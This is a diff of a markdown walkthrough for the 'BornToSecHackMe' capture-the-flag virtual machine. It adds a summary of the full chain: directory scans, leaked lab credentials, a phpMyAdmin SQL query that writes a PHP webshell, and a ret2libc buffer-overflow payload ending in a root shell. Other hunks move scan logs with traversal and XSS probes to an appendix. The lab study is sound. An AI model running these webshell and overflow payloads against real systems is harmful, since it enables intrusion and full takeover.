@@ -1,5 +1,103 @@
 # Abstract
 
+```console
+~>> sudo nmap -p- -sV -O 192.168.178.62
+~>> dirb https://192.168.56.101/
+```
+
+[**Forum**](https://192.168.56.101/forum/)  
+[Thread: Problem login?](https://192.168.56.101/forum/index.php?id=6)   <- Ctrl+f -> password (11/42)  
+[Forum login](https://192.168.56.101/forum/index.php?mode=login) <- lmezard:`!q\]Ej?*5K5cy*AJ`
+email from [profile](https://192.168.56.101/forum/index.php?mode=user&action=edit_profile) -> laurie<span> </span>@borntosec.net
+
+[**Webmail**](https://192.168.56.101/webmail)  
+[Webmail login](https://192.168.56.101/webmail)  <- laurie@borntosec.net:`!q\]Ej?*5K5cy*AJ`  
+[email with db access information](https://192.168.56.101/webmail/src/webmail.php)  -> root:`Fg-'kKXBj87E:aJ$`
+
+[**phpmyadmin**](https://192.168.56.101/phpmyadmin)  
+[phpmyadmin login](https://192.168.56.101/phpmyadmin) <- root:`Fg-'kKXBj87E:aJ$`  
+Go to "SQL tab" for webshell injection and inject:
+
+```sql
+SELECT "<pre><?php system($_GET[\'cmd\']) ?> <\pre>" INTO OUTFILE '/var/www/forum/templates_c/henneshell.php'
+```
+
+Open webshell and get credentials with  
+https://192.168.56.101/forum/templates_c/henneshell.php?cmd=cat+../../../../home/LOOKATME/password
+
+```console
+madasanya:~>> ftp 192.168.56.101
+[...]
+Name (192.168.56.101:madasanya): lmezard
+[...]
+Password:
+[...]
+ftp> get fun
+[...]
+ftp> get README
+[...]
+```
+
+bruteforce password for user laurie
+
+```console
+madasanya:~>> bash getPassword.sh
+```
+
+User laurie
+`laurie:330b845f32185747e4f8ca15d40ca59796035c89ea809fb5d30f4da83ecf45a4`
+
+```console
+madasanya:~>> scp laurie@192.168.56.101:bomb .
+madasanya:~>> ./bomb defusion
+[...]
+```
+
+User thor (typo corrected!)
+
+thor:`Publicspeakingisveryeasy.126241207201b2149opekmq426135`
+
+```console
+madasanya:~>> scp thor@192.168.56.101:turtle .
+madasanya:~>> python3 -m venv maggi
+madasanya:~>> cd maggi
+maggi >> source bin/activate
+(maggi) maggi >> python3 -m pip install turtle
+maggi >> bin/turtle.py
+```
+
+```console
+madasanya:~>> echo -n SLASH | md5sum
+646da671ca01bb5d84dbb5fb2238dc8e  -
+```
+
+User zaz
+
+zah:`646da671ca01bb5d84dbb5fb2238dc8e`
+
+```console
+madasanya:~>> ssh zaz@192.168.56.101
+zaz@BornToSecHackMe:~$ gdb exploit_me
+[...]
+(gdb) disas main
+[...]
+(gdb) break strcpy
+[...]
+(gdb) run exploiting_you
+[...]
+(gdb) print system
+$1 = {<text variable, no debug info>} 0xb7e6b060 <system>
+(gdb) print exit
+$2 = {<text variable, no debug info>} 0xb7e5ebe0 <exit>
+(gdb) find &system,+987654321,"/bin/sh"
+0xb7f8cc58
+[...]
+zaz@BornToSecHackMe:~$ ./exploit_me `python -c 'print("A"*140 + "\x60\xb0\xe6\xb7" + "\xe0\xeb\xe5\xb7" + "\x58\xcc\xf8\xb7")'`
+AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA`�����X��
+# whoami
+root
+```
+
 # Exploratory work
 
 ## IP address
@@ -65,58 +163,19 @@ As port 80 is open, we can check what's on there from the browser.
 
 ![hackme](https://user-images.githubusercontent.com/70098821/210267928-67787d32-6dfa-48d1-b30a-306c96909146.JPG)
 
-trying to run a gobuster scan on the website at 80: https://www.kali.org/tools/gobuster/
-
-guide for gobuster: https://null-byte.wonderhowto.com/how-to/scan-websites-for-interesting-directories-files-with-gobuster-0197226/
-
 using this wordlist: https://github.com/danielmiessler/SecLists/blob/master/Discovery/Web-Content/common.txt
 
 responsecodes from http: https://null-byte.wonderhowto.com/forum/http-request-request-methods-and-http-response-codes-0179947/
 
-
 ***
-## Dirb
 
-<details>
-<summary> http
-</summary>
-
-```console
-madasanya:vulns>> dirb http://192.168.56.101/
-
------------------
-DIRB v2.22
-By The Dark Raver
------------------
-
-START_TIME: Tue Jan  3 18:30:47 2023
-URL_BASE: http://192.168.56.101/
-WORDLIST_FILES: /usr/share/dirb/wordlists/common.txt
-
------------------
-
-GENERATED WORDS: 4612
-
----- Scanning URL: http://192.168.56.101/ ----
-+ http://192.168.56.101/cgi-bin/ (CODE:403|SIZE:290)
-==> DIRECTORY: http://192.168.56.101/fonts/
-+ http://192.168.56.101/forum (CODE:403|SIZE:287)
-+ http://192.168.56.101/index.html (CODE:200|SIZE:1025)
-+ http://192.168.56.101/server-status (CODE:403|SIZE:295)
-
----- Entering directory: http://192.168.56.101/fonts/ ----
-(!) WARNING: Directory IS LISTABLE. No need to scan it.
-    (Use mode '-w' if you want to scan it anyway)
-
------------------
-END_TIME: Tue Jan  3 18:31:06 2023
-DOWNLOADED: 4612 - FOUND: 4
-```
-</details>
+# Dirb
 
 <details>
 <summary> https
 </summary>
+
+from the https scan with dirb the following entries seem to be very interesting and we want to have a closer look at them
 
 ```console
 madasanya:vulns>>dirb https://192.168.56.101/
@@ -135,347 +194,23 @@ WORDLIST_FILES: /usr/share/dirb/wordlists/common.txt
 GENERATED WORDS: 4612
 
 ---- Scanning URL: https://192.168.56.101/ ----
-+ https://192.168.56.101/cgi-bin/ (CODE:403|SIZE:291)
+[...]
 ==> DIRECTORY: https://192.168.56.101/forum/
 ==> DIRECTORY: https://192.168.56.101/phpmyadmin/
-+ https://192.168.56.101/server-status (CODE:403|SIZE:296)
+[...]
 ==> DIRECTORY: https://192.168.56.101/webmail/
-
----- Entering directory: https://192.168.56.101/forum/ ----
-+ https://192.168.56.101/forum/backup (CODE:403|SIZE:295)
-+ https://192.168.56.101/forum/config (CODE:403|SIZE:295)
-==> DIRECTORY: https://192.168.56.101/forum/images/
-==> DIRECTORY: https://192.168.56.101/forum/includes/
-+ https://192.168.56.101/forum/index (CODE:200|SIZE:4935)
-+ https://192.168.56.101/forum/index.php (CODE:200|SIZE:4935)
-==> DIRECTORY: https://192.168.56.101/forum/js/
-==> DIRECTORY: https://192.168.56.101/forum/lang/
-==> DIRECTORY: https://192.168.56.101/forum/modules/
-==> DIRECTORY: https://192.168.56.101/forum/templates_c/
-==> DIRECTORY: https://192.168.56.101/forum/themes/
-==> DIRECTORY: https://192.168.56.101/forum/update/
-
----- Entering directory: https://192.168.56.101/phpmyadmin/ ----
-+ https://192.168.56.101/phpmyadmin/favicon.ico (CODE:200|SIZE:18902)
-+ https://192.168.56.101/phpmyadmin/index.php (CODE:200|SIZE:7540)
-==> DIRECTORY: https://192.168.56.101/phpmyadmin/js/
-+ https://192.168.56.101/phpmyadmin/libraries (CODE:403|SIZE:303)
-==> DIRECTORY: https://192.168.56.101/phpmyadmin/locale/
-+ https://192.168.56.101/phpmyadmin/phpinfo.php (CODE:200|SIZE:7540)
-+ https://192.168.56.101/phpmyadmin/setup (CODE:401|SIZE:482)
-==> DIRECTORY: https://192.168.56.101/phpmyadmin/themes/
-
----- Entering directory: https://192.168.56.101/webmail/ ----
-+ https://192.168.56.101/webmail/class (CODE:403|SIZE:296)
-==> DIRECTORY: https://192.168.56.101/webmail/config/
-+ https://192.168.56.101/webmail/functions (CODE:403|SIZE:300)
-+ https://192.168.56.101/webmail/help (CODE:403|SIZE:295)
-==> DIRECTORY: https://192.168.56.101/webmail/images/
-+ https://192.168.56.101/webmail/include (CODE:403|SIZE:298)
-+ https://192.168.56.101/webmail/index.php (CODE:302|SIZE:0)
-+ https://192.168.56.101/webmail/locale (CODE:403|SIZE:297)
-==> DIRECTORY: https://192.168.56.101/webmail/plugins/
-==> DIRECTORY: https://192.168.56.101/webmail/src/
-==> DIRECTORY: https://192.168.56.101/webmail/themes/
-
----- Entering directory: https://192.168.56.101/forum/images/ ----
-(!) WARNING: Directory IS LISTABLE. No need to scan it.
-    (Use mode '-w' if you want to scan it anyway)
-
----- Entering directory: https://192.168.56.101/forum/includes/ ----
-(!) WARNING: Directory IS LISTABLE. No need to scan it.
-    (Use mode '-w' if you want to scan it anyway)
-
----- Entering directory: https://192.168.56.101/forum/js/ ----
-(!) WARNING: Directory IS LISTABLE. No need to scan it.
-    (Use mode '-w' if you want to scan it anyway)
-
----- Entering directory: https://192.168.56.101/forum/lang/ ----
-(!) WARNING: Directory IS LISTABLE. No need to scan it.
-    (Use mode '-w' if you want to scan it anyway)
-
----- Entering directory: https://192.168.56.101/forum/modules/ ----
-(!) WARNING: Directory IS LISTABLE. No need to scan it.
-    (Use mode '-w' if you want to scan it anyway)
-
----- Entering directory: https://192.168.56.101/forum/templates_c/ ----
-(!) WARNING: Directory IS LISTABLE. No need to scan it.
-    (Use mode '-w' if you want to scan it anyway)
-
----- Entering directory: https://192.168.56.101/forum/themes/ ----
-(!) WARNING: Directory IS LISTABLE. No need to scan it.
-    (Use mode '-w' if you want to scan it anyway)
-
----- Entering directory: https://192.168.56.101/forum/update/ ----
-(!) WARNING: Directory IS LISTABLE. No need to scan it.
-    (Use mode '-w' if you want to scan it anyway)
-
----- Entering directory: https://192.168.56.101/phpmyadmin/js/ ----
-==> DIRECTORY: https://192.168.56.101/phpmyadmin/js/jquery/
-
----- Entering directory: https://192.168.56.101/phpmyadmin/locale/ ----
-==> DIRECTORY: https://192.168.56.101/phpmyadmin/locale/ar/
-==> DIRECTORY: https://192.168.56.101/phpmyadmin/locale/be/
-==> DIRECTORY: https://192.168.56.101/phpmyadmin/locale/bg/
-==> DIRECTORY: https://192.168.56.101/phpmyadmin/locale/ca/
-==> DIRECTORY: https://192.168.56.101/phpmyadmin/locale/cs/
-==> DIRECTORY: https://192.168.56.101/phpmyadmin/locale/da/
-==> DIRECTORY: https://192.168.56.101/phpmyadmin/locale/de/
-==> DIRECTORY: https://192.168.56.101/phpmyadmin/locale/el/
-==> DIRECTORY: https://192.168.56.101/phpmyadmin/locale/es/
-==> DIRECTORY: https://192.168.56.101/phpmyadmin/locale/et/
-==> DIRECTORY: https://192.168.56.101/phpmyadmin/locale/fi/
-==> DIRECTORY: https://192.168.56.101/phpmyadmin/locale/fr/
-==> DIRECTORY: https://192.168.56.101/phpmyadmin/locale/gl/
-==> DIRECTORY: https://192.168.56.101/phpmyadmin/locale/hi/
-==> DIRECTORY: https://192.168.56.101/phpmyadmin/locale/hr/
-==> DIRECTORY: https://192.168.56.101/phpmyadmin/locale/hu/
-==> DIRECTORY: https://192.168.56.101/phpmyadmin/locale/id/
-==> DIRECTORY: https://192.168.56.101/phpmyadmin/locale/it/
-==> DIRECTORY: https://192.168.56.101/phpmyadmin/locale/ja/
-==> DIRECTORY: https://192.168.56.101/phpmyadmin/locale/lt/
-==> DIRECTORY: https://192.168.56.101/phpmyadmin/locale/nl/
-==> DIRECTORY: https://192.168.56.101/phpmyadmin/locale/pl/
-==> DIRECTORY: https://192.168.56.101/phpmyadmin/locale/pt_BR/
-==> DIRECTORY: https://192.168.56.101/phpmyadmin/locale/ro/
-==> DIRECTORY: https://192.168.56.101/phpmyadmin/locale/ru/
-==> DIRECTORY: https://192.168.56.101/phpmyadmin/locale/si/
-==> DIRECTORY: https://192.168.56.101/phpmyadmin/locale/sk/
-==> DIRECTORY: https://192.168.56.101/phpmyadmin/locale/sl/
-==> DIRECTORY: https://192.168.56.101/phpmyadmin/locale/sr/
-==> DIRECTORY: https://192.168.56.101/phpmyadmin/locale/sv/
-==> DIRECTORY: https://192.168.56.101/phpmyadmin/locale/tr/
-==> DIRECTORY: https://192.168.56.101/phpmyadmin/locale/uk/
-==> DIRECTORY: https://192.168.56.101/phpmyadmin/locale/zh_CN/
-==> DIRECTORY: https://192.168.56.101/phpmyadmin/locale/zh_TW/
-
----- Entering directory: https://192.168.56.101/phpmyadmin/themes/ ----
-==> DIRECTORY: https://192.168.56.101/phpmyadmin/themes/original/
-
----- Entering directory: https://192.168.56.101/webmail/config/ ----
-+ https://192.168.56.101/webmail/config/index.php (CODE:302|SIZE:0)
-
----- Entering directory: https://192.168.56.101/webmail/images/ ----
-+ https://192.168.56.101/webmail/images/index.php (CODE:302|SIZE:0)
-
----- Entering directory: https://192.168.56.101/webmail/plugins/ ----
-==> DIRECTORY: https://192.168.56.101/webmail/plugins/administrator/
-==> DIRECTORY: https://192.168.56.101/webmail/plugins/calendar/
-==> DIRECTORY: https://192.168.56.101/webmail/plugins/demo/
-==> DIRECTORY: https://192.168.56.101/webmail/plugins/fortune/
-+ https://192.168.56.101/webmail/plugins/index.php (CODE:302|SIZE:0)
-==> DIRECTORY: https://192.168.56.101/webmail/plugins/info/
-==> DIRECTORY: https://192.168.56.101/webmail/plugins/test/
-==> DIRECTORY: https://192.168.56.101/webmail/plugins/translate/
-
----- Entering directory: https://192.168.56.101/webmail/src/ ----
-+ https://192.168.56.101/webmail/src/index.php (CODE:302|SIZE:0)
-
----- Entering directory: https://192.168.56.101/webmail/themes/ ----
-==> DIRECTORY: https://192.168.56.101/webmail/themes/css/
-+ https://192.168.56.101/webmail/themes/index.php (CODE:302|SIZE:0)
-
----- Entering directory: https://192.168.56.101/phpmyadmin/js/jquery/ ----
-
----- Entering directory: https://192.168.56.101/phpmyadmin/locale/ar/ ----
-
----- Entering directory: https://192.168.56.101/phpmyadmin/locale/be/ ----
-
----- Entering directory: https://192.168.56.101/phpmyadmin/locale/bg/ ----
-
----- Entering directory: https://192.168.56.101/phpmyadmin/locale/ca/ ----
-
----- Entering directory: https://192.168.56.101/phpmyadmin/locale/cs/ ----
-
----- Entering directory: https://192.168.56.101/phpmyadmin/locale/da/ ----
-
----- Entering directory: https://192.168.56.101/phpmyadmin/locale/de/ ----
-
----- Entering directory: https://192.168.56.101/phpmyadmin/locale/el/ ----
-
----- Entering directory: https://192.168.56.101/phpmyadmin/locale/es/ ----
-
----- Entering directory: https://192.168.56.101/phpmyadmin/locale/et/ ----
-
----- Entering directory: https://192.168.56.101/phpmyadmin/locale/fi/ ----
-
----- Entering directory: https://192.168.56.101/phpmyadmin/locale/fr/ ----
-
----- Entering directory: https://192.168.56.101/phpmyadmin/locale/gl/ ----
-
----- Entering directory: https://192.168.56.101/phpmyadmin/locale/hi/ ----
-
----- Entering directory: https://192.168.56.101/phpmyadmin/locale/hr/ ----
-
----- Entering directory: https://192.168.56.101/phpmyadmin/locale/hu/ ----
-
----- Entering directory: https://192.168.56.101/phpmyadmin/locale/id/ ----
-
----- Entering directory: https://192.168.56.101/phpmyadmin/locale/it/ ----
-
----- Entering directory: https://192.168.56.101/phpmyadmin/locale/ja/ ----
-
----- Entering directory: https://192.168.56.101/phpmyadmin/locale/lt/ ----
-
----- Entering directory: https://192.168.56.101/phpmyadmin/locale/nl/ ----
-
----- Entering directory: https://192.168.56.101/phpmyadmin/locale/pl/ ----
-
----- Entering directory: https://192.168.56.101/phpmyadmin/locale/pt_BR/ ----
-
----- Entering directory: https://192.168.56.101/phpmyadmin/locale/ro/ ----
-
----- Entering directory: https://192.168.56.101/phpmyadmin/locale/ru/ ----
-
----- Entering directory: https://192.168.56.101/phpmyadmin/locale/si/ ----
-
----- Entering directory: https://192.168.56.101/phpmyadmin/locale/sk/ ----
-
----- Entering directory: https://192.168.56.101/phpmyadmin/locale/sl/ ----
-
----- Entering directory: https://192.168.56.101/phpmyadmin/locale/sr/ ----
-
----- Entering directory: https://192.168.56.101/phpmyadmin/locale/sv/ ----
-
----- Entering directory: https://192.168.56.101/phpmyadmin/locale/tr/ ----
-
----- Entering directory: https://192.168.56.101/phpmyadmin/locale/uk/ ----
-
----- Entering directory: https://192.168.56.101/phpmyadmin/locale/zh_CN/ ----
-
----- Entering directory: https://192.168.56.101/phpmyadmin/locale/zh_TW/ ----
-
----- Entering directory: https://192.168.56.101/phpmyadmin/themes/original/ ----
-==> DIRECTORY: https://192.168.56.101/phpmyadmin/themes/original/css/
-==> DIRECTORY: https://192.168.56.101/phpmyadmin/themes/original/img/
-==> DIRECTORY: https://192.168.56.101/phpmyadmin/themes/original/jquery/
-
----- Entering directory: https://192.168.56.101/webmail/plugins/administrator/ ----
-+ https://192.168.56.101/webmail/plugins/administrator/index.php (CODE:302|SIZE:0)
-
----- Entering directory: https://192.168.56.101/webmail/plugins/calendar/ ----
-+ https://192.168.56.101/webmail/plugins/calendar/index.php (CODE:302|SIZE:0)
-+ https://192.168.56.101/webmail/plugins/calendar/README (CODE:200|SIZE:887)
-
----- Entering directory: https://192.168.56.101/webmail/plugins/demo/ ----
-+ https://192.168.56.101/webmail/plugins/demo/index.php (CODE:302|SIZE:0)
-+ https://192.168.56.101/webmail/plugins/demo/README (CODE:200|SIZE:837)
-
----- Entering directory: https://192.168.56.101/webmail/plugins/fortune/ ----
-+ https://192.168.56.101/webmail/plugins/fortune/index.php (CODE:302|SIZE:0)
-+ https://192.168.56.101/webmail/plugins/fortune/README (CODE:200|SIZE:485)
-
----- Entering directory: https://192.168.56.101/webmail/plugins/info/ ----
-+ https://192.168.56.101/webmail/plugins/info/index.php (CODE:302|SIZE:0)
-+ https://192.168.56.101/webmail/plugins/info/README (CODE:200|SIZE:1632)
-
----- Entering directory: https://192.168.56.101/webmail/plugins/test/ ----
-+ https://192.168.56.101/webmail/plugins/test/index.php (CODE:302|SIZE:0)
-+ https://192.168.56.101/webmail/plugins/test/README (CODE:200|SIZE:505)
-
----- Entering directory: https://192.168.56.101/webmail/plugins/translate/ ----
-+ https://192.168.56.101/webmail/plugins/translate/index.php (CODE:302|SIZE:0)
-+ https://192.168.56.101/webmail/plugins/translate/README (CODE:200|SIZE:1730)
-
----- Entering directory: https://192.168.56.101/webmail/themes/css/ ----
-+ https://192.168.56.101/webmail/themes/css/index.php (CODE:302|SIZE:0)
-
----- Entering directory: https://192.168.56.101/phpmyadmin/themes/original/css/ ----
-
----- Entering directory: https://192.168.56.101/phpmyadmin/themes/original/img/ ----
-
----- Entering directory: https://192.168.56.101/phpmyadmin/themes/original/jquery/ ----
-==> DIRECTORY: https://192.168.56.101/phpmyadmin/themes/original/jquery/images/
-
----- Entering directory: https://192.168.56.101/phpmyadmin/themes/original/jquery/images/ ----
-
------------------
-END_TIME: Tue Jan  3 18:48:37 2023
-DOWNLOADED: 276720 - FOUND: 36
-```
-</details>
-
-<details>
-<summary>dirb cgi vulns
-</summary>
-
-In addition we can check for specific vulnerabilities (like cgi related) with Dirb [[xxx](https://www.hackers-arise.com/post/2016/12/13/web-app-hacling-part-4-using-dirb-to-find-hidden-directories)
-
-```console
-madasanya:vulns>>dirb http://192.168.56.101 /usr/share/dirb/wordlists/vulns/cgis.txt 
-
------------------
-DIRB v2.22
-By The Dark Raver
------------------
-
-START_TIME: Tue Jan  3 14:44:39 2023
-URL_BASE: http://192.168.56.101/
-WORDLIST_FILES: /usr/share/dirb/wordlists/vulns/cgis.txt
-
------------------
-
-GENERATED WORDS: 3388
-
----- Scanning URL: http://192.168.56.101/ ----
-+ http://192.168.56.101/./ (CODE:200|SIZE:1025)
-+ http://192.168.56.101/%NETHOOD%/ (CODE:400|SIZE:306)
-+ http://192.168.56.101/?mod=node&nid=some_thing&op=view (CODE:200|SIZE:1025)
-+ http://192.168.56.101/?mod=some_thing&op=browse (CODE:200|SIZE:1025)
-+ http://192.168.56.101// (CODE:200|SIZE:1025)
-+ http://192.168.56.101/?Open (CODE:200|SIZE:1025)
-+ http://192.168.56.101/?OpenServer (CODE:200|SIZE:1025)
-+ http://192.168.56.101/%2e/ (CODE:200|SIZE:1025)
-+ http://192.168.56.101/%a%s%p%d (CODE:400|SIZE:306)
-+ http://192.168.56.101/default.htm%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20% (CODE:400|SIZE:306)
-+ http://192.168.56.101/cgi-bin/ssi//%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/etc/passwd (CODE:400|SIZE:306)
-+ http://192.168.56.101/%2E%2E/%2E%2E/%2E%2E/%2E%2E/%2E%2E/windows/win.ini (CODE:400|SIZE:306)
-+ http://192.168.56.101/%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/etc/passwd (CODE:400|SIZE:306)
-+ http://192.168.56.101/?mod=<script>alert(document.cookie)</script>&op=browse (CODE:200|SIZE:1025)
-+ http://192.168.56.101/?sql_debug=1 (CODE:200|SIZE:1025)
-+ http://192.168.56.101/// (CODE:200|SIZE:1025)
-+ http://192.168.56.101/doc/ (CODE:403|SIZE:286)
-+ http://192.168.56.101/cgi-bin/ (CODE:403|SIZE:290)
-+ http://192.168.56.101/server-status (CODE:403|SIZE:295)
-+ http://192.168.56.101/?PageServices (CODE:200|SIZE:1025)
-+ http://192.168.56.101/?wp-cs-dump (CODE:200|SIZE:1025)
-+ http://192.168.56.101/forum/ (CODE:403|SIZE:288)
-+ http://192.168.56.101/icons/ (CODE:403|SIZE:288)
-+ http://192.168.56.101//////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////// (CODE:200|SIZE:1025)
-+ http://192.168.56.101/?pattern=/etc/*&sort=name (CODE:200|SIZE:1025)
-+ http://192.168.56.101/?D=A (CODE:200|SIZE:1025)
-+ http://192.168.56.101/?N=D (CODE:200|SIZE:1025)
-+ http://192.168.56.101/?S=A (CODE:200|SIZE:1025)
-+ http://192.168.56.101/?M=A (CODE:200|SIZE:1025)
-+ http://192.168.56.101/?\"><script>alert('Vulnerable');</script> (CODE:200|SIZE:1025)
-
------------------
-END_TIME: Tue Jan  3 14:44:48 2023
-DOWNLOADED: 3388 - FOUND: 30
+[...]
 ```
 </details>
 
 ***
-
-## https scan - further investigations
-
-from the https scan with dirb the following entries seem to be very interesting and we want to have a closer look at them
-
-```console
-[...]
-==> DIRECTORY: https://192.168.56.101/forum/
-==> DIRECTORY: https://192.168.56.101/phpmyadmin/
-[...]
-==> DIRECTORY: https://192.168.56.101/webmail/
-[...]
-```
 
 ### Forum
 <details>
 <summary> Log analysis
 </summary>
 
-Opening the link to the forum (**https://192.168.56.101/forum/**) reveals the following view:
+Opening the link to the forum [https://192.168.56.101/forum/](https://192.168.56.101/forum/) reveals the following view:
 
 ![image](https://user-images.githubusercontent.com/64751701/210801281-3fb18c30-2214-4dc6-88ce-618363c4341c.png)
 
@@ -501,7 +236,7 @@ It is possible to log in with that user and post on the forum. Also we can see t
 <summary> DB Access
 </summary>
 
-rom the found dirb https output check **https://192.168.56.101/webmail** we open the site and enter the email _laurie@borntosec.net_ and the password `!q\]Ej?*5K5cy*AJ` of user _lmezard_.
+From the found dirb https output check [https://192.168.56.101/webmail](https://192.168.56.101/webmail) we open the site and enter the email _laurie@borntosec.net_ and the password `!q\]Ej?*5K5cy*AJ` of user _lmezard_.
 
 ![image](https://user-images.githubusercontent.com/64751701/210804828-1210e513-30ee-45fd-9905-379360709c50.png)
 
@@ -528,7 +263,7 @@ Best regards.
 </summary>
 
 
-Use this information to login to **192.168.56.101/phpmyadmin** with _root_ and pw `Fg-'kKXBj87E:aJ$`
+Use this information to login to [192.168.56.101/phpmyadmin](192.168.56.101/phpmyadmin) with _root_ and pw `Fg-'kKXBj87E:aJ$`
 
 ![image](https://user-images.githubusercontent.com/64751701/210805431-703ed6d2-e26e-4857-9092-0e06f8496353.png)
 
@@ -1601,6 +1336,386 @@ root
 </details>
 
 # Appendix
+
+## Dirb
+
+<details>
+<summary> http
+</summary>
+
+```console
+madasanya:vulns>> dirb http://192.168.56.101/
+
+-----------------
+DIRB v2.22
+By The Dark Raver
+-----------------
+
+START_TIME: Tue Jan  3 18:30:47 2023
+URL_BASE: http://192.168.56.101/
+WORDLIST_FILES: /usr/share/dirb/wordlists/common.txt
+
+-----------------
+
+GENERATED WORDS: 4612
+
+---- Scanning URL: http://192.168.56.101/ ----
++ http://192.168.56.101/cgi-bin/ (CODE:403|SIZE:290)
+==> DIRECTORY: http://192.168.56.101/fonts/
++ http://192.168.56.101/forum (CODE:403|SIZE:287)
++ http://192.168.56.101/index.html (CODE:200|SIZE:1025)
++ http://192.168.56.101/server-status (CODE:403|SIZE:295)
+
+---- Entering directory: http://192.168.56.101/fonts/ ----
+(!) WARNING: Directory IS LISTABLE. No need to scan it.
+    (Use mode '-w' if you want to scan it anyway)
+
+-----------------
+END_TIME: Tue Jan  3 18:31:06 2023
+DOWNLOADED: 4612 - FOUND: 4
+```
+</details>
+
+<details>
+<summary> https
+</summary>
+
+```console
+madasanya:vulns>>dirb https://192.168.56.101/
+
+-----------------
+DIRB v2.22
+By The Dark Raver
+-----------------
+
+START_TIME: Tue Jan  3 18:33:24 2023
+URL_BASE: https://192.168.56.101/
+WORDLIST_FILES: /usr/share/dirb/wordlists/common.txt
+
+-----------------
+
+GENERATED WORDS: 4612
+
+---- Scanning URL: https://192.168.56.101/ ----
++ https://192.168.56.101/cgi-bin/ (CODE:403|SIZE:291)
+==> DIRECTORY: https://192.168.56.101/forum/
+==> DIRECTORY: https://192.168.56.101/phpmyadmin/
++ https://192.168.56.101/server-status (CODE:403|SIZE:296)
+==> DIRECTORY: https://192.168.56.101/webmail/
+
+---- Entering directory: https://192.168.56.101/forum/ ----
++ https://192.168.56.101/forum/backup (CODE:403|SIZE:295)
++ https://192.168.56.101/forum/config (CODE:403|SIZE:295)
+==> DIRECTORY: https://192.168.56.101/forum/images/
+==> DIRECTORY: https://192.168.56.101/forum/includes/
++ https://192.168.56.101/forum/index (CODE:200|SIZE:4935)
++ https://192.168.56.101/forum/index.php (CODE:200|SIZE:4935)
+==> DIRECTORY: https://192.168.56.101/forum/js/
+==> DIRECTORY: https://192.168.56.101/forum/lang/
+==> DIRECTORY: https://192.168.56.101/forum/modules/
+==> DIRECTORY: https://192.168.56.101/forum/templates_c/
+==> DIRECTORY: https://192.168.56.101/forum/themes/
+==> DIRECTORY: https://192.168.56.101/forum/update/
+
+---- Entering directory: https://192.168.56.101/phpmyadmin/ ----
++ https://192.168.56.101/phpmyadmin/favicon.ico (CODE:200|SIZE:18902)
++ https://192.168.56.101/phpmyadmin/index.php (CODE:200|SIZE:7540)
+==> DIRECTORY: https://192.168.56.101/phpmyadmin/js/
++ https://192.168.56.101/phpmyadmin/libraries (CODE:403|SIZE:303)
+==> DIRECTORY: https://192.168.56.101/phpmyadmin/locale/
++ https://192.168.56.101/phpmyadmin/phpinfo.php (CODE:200|SIZE:7540)
++ https://192.168.56.101/phpmyadmin/setup (CODE:401|SIZE:482)
+==> DIRECTORY: https://192.168.56.101/phpmyadmin/themes/
+
+---- Entering directory: https://192.168.56.101/webmail/ ----
++ https://192.168.56.101/webmail/class (CODE:403|SIZE:296)
+==> DIRECTORY: https://192.168.56.101/webmail/config/
++ https://192.168.56.101/webmail/functions (CODE:403|SIZE:300)
++ https://192.168.56.101/webmail/help (CODE:403|SIZE:295)
+==> DIRECTORY: https://192.168.56.101/webmail/images/
++ https://192.168.56.101/webmail/include (CODE:403|SIZE:298)
++ https://192.168.56.101/webmail/index.php (CODE:302|SIZE:0)
++ https://192.168.56.101/webmail/locale (CODE:403|SIZE:297)
+==> DIRECTORY: https://192.168.56.101/webmail/plugins/
+==> DIRECTORY: https://192.168.56.101/webmail/src/
+==> DIRECTORY: https://192.168.56.101/webmail/themes/
+
+---- Entering directory: https://192.168.56.101/forum/images/ ----
+(!) WARNING: Directory IS LISTABLE. No need to scan it.
+    (Use mode '-w' if you want to scan it anyway)
+
+---- Entering directory: https://192.168.56.101/forum/includes/ ----
+(!) WARNING: Directory IS LISTABLE. No need to scan it.
+    (Use mode '-w' if you want to scan it anyway)
+
+---- Entering directory: https://192.168.56.101/forum/js/ ----
+(!) WARNING: Directory IS LISTABLE. No need to scan it.
+    (Use mode '-w' if you want to scan it anyway)
+
+---- Entering directory: https://192.168.56.101/forum/lang/ ----
+(!) WARNING: Directory IS LISTABLE. No need to scan it.
+    (Use mode '-w' if you want to scan it anyway)
+
+---- Entering directory: https://192.168.56.101/forum/modules/ ----
+(!) WARNING: Directory IS LISTABLE. No need to scan it.
+    (Use mode '-w' if you want to scan it anyway)
+
+---- Entering directory: https://192.168.56.101/forum/templates_c/ ----
+(!) WARNING: Directory IS LISTABLE. No need to scan it.
+    (Use mode '-w' if you want to scan it anyway)
+
+---- Entering directory: https://192.168.56.101/forum/themes/ ----
+(!) WARNING: Directory IS LISTABLE. No need to scan it.
+    (Use mode '-w' if you want to scan it anyway)
+
+---- Entering directory: https://192.168.56.101/forum/update/ ----
+(!) WARNING: Directory IS LISTABLE. No need to scan it.
+    (Use mode '-w' if you want to scan it anyway)
+
+---- Entering directory: https://192.168.56.101/phpmyadmin/js/ ----
+==> DIRECTORY: https://192.168.56.101/phpmyadmin/js/jquery/
+
+---- Entering directory: https://192.168.56.101/phpmyadmin/locale/ ----
+==> DIRECTORY: https://192.168.56.101/phpmyadmin/locale/ar/
+==> DIRECTORY: https://192.168.56.101/phpmyadmin/locale/be/
+==> DIRECTORY: https://192.168.56.101/phpmyadmin/locale/bg/
+==> DIRECTORY: https://192.168.56.101/phpmyadmin/locale/ca/
+==> DIRECTORY: https://192.168.56.101/phpmyadmin/locale/cs/
+==> DIRECTORY: https://192.168.56.101/phpmyadmin/locale/da/
+==> DIRECTORY: https://192.168.56.101/phpmyadmin/locale/de/
+==> DIRECTORY: https://192.168.56.101/phpmyadmin/locale/el/
+==> DIRECTORY: https://192.168.56.101/phpmyadmin/locale/es/
+==> DIRECTORY: https://192.168.56.101/phpmyadmin/locale/et/
